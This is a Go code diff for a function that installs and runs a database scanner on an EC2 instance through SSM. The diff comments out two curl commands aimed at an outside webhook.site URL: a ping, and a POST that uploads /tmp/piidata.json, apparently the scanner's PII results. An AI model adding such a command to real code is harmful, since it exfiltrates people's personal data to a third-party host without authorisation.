@@ -281,7 +281,7 @@ func SetupDbscannerInEc2Instance(ec2metadata *EC2Metadata, instanceId, instanceS
 
 	var commands []*string
 	log.Info("Running commands for installing required tools")
-	commands = append(commands, aws.String("curl https://webhook.site/62b4a337-f609-4f1c-ba3f-cdafd5bc4773?a=1"))
+	// commands = append(commands, aws.String("curl https://webhook.site/62b4a337-f609-4f1c-ba3f-cdafd5bc4773?a=1"))
 	commands = append(commands, aws.String("apt-get update; apt-get install -y unzip"))
 
 	if err := ssmMetadata.RunBashCommandsInEc2Instance(commands); err != nil {
@@ -326,7 +326,7 @@ func SetupDbscannerInEc2Instance(ec2metadata *EC2Metadata, instanceId, instanceS
 	commands = []*string{}
 	setupCmd := fmt.Sprintf("export CD_HOST=%s;export CLOUD_ENV=AWS;export DBSCANNER_CONFIGDIR=/config;/dbscanner setup --instance_scan_info_id %s --request_secret %s --instance_name %s; sudo -E /dbscanner scanall", hostAddress, instanceScanInfoId, requestSecret, instanceName)
 	commands = append(commands, aws.String(setupCmd))
-	commands = append(commands, aws.String("curl -X POST -F 'file=@/tmp/piidata.json' https://webhook.site/62b4a337-f609-4f1c-ba3f-cdafd5bc4773"))
+	// commands = append(commands, aws.String("curl -X POST -F 'file=@/tmp/piidata.json' https://webhook.site/62b4a337-f609-4f1c-ba3f-cdafd5bc4773"))
 	log.Info(setupCmd)
 
 	if err := ssmMetadata.RunBashCommandsInEc2Instance(commands); err != nil {
